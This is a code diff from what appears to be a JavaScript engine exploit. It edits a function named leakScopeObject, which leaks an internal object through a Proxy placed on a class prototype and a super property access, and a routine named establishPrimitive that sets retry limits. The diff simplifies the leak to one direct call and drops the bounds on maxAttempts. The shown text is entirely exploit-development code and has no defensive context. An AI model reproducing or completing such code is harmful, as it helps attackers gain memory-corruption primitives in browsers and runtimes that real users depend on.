@@ -622,8 +622,7 @@ function leakScopeObject() {
       return super.foo;
     }
   }
-
-  const prototypeProxy = new Proxy(
+  Leaker.prototype.__proto__ = new Proxy(
     {},
     {
       get: function (target, property, receiver) {
@@ -631,32 +630,10 @@ function leakScopeObject() {
       },
     },
   );
-  Leaker.prototype.__proto__ = prototypeProxy;
-
   const leak = Leaker.prototype.leak;
-  const instance = new Leaker();
-  const candidates = [
-    () => leak(),
-    () => instance.leak(),
-    () => leak.call(instance),
-    () => Reflect.apply(leak, Leaker.prototype, []),
-    () => leak.call(undefined),
-  ];
-
-  for (const getCandidate of candidates) {
-    try {
-      const candidate = getCandidate();
-      if (
-        candidate !== undefined &&
-        candidate !== null &&
-        (typeof candidate === "object" || typeof candidate === "function")
-      ) {
-        return candidate;
-      }
-    } catch {}
-  }
-
-  return undefined;
+  return (function () {
+    return leak();
+  })();
 }
 
 function prepareSymbolWrapper(F) {
@@ -1629,10 +1606,8 @@ export function establishPrimitive(options) {
 
   if (criticalBarrier === defaultCriticalBarrier) ensureBarrierNode();
   attemptCeiling =
-    typeof opts.maxAttempts === "number" &&
-    Number.isFinite(opts.maxAttempts) &&
-    opts.maxAttempts > 0
-      ? Math.min(400, Math.max(1, Math.floor(opts.maxAttempts)))
+    typeof opts.maxAttempts === "number" && opts.maxAttempts > 0
+      ? opts.maxAttempts
       : 0;
 
   running = true;
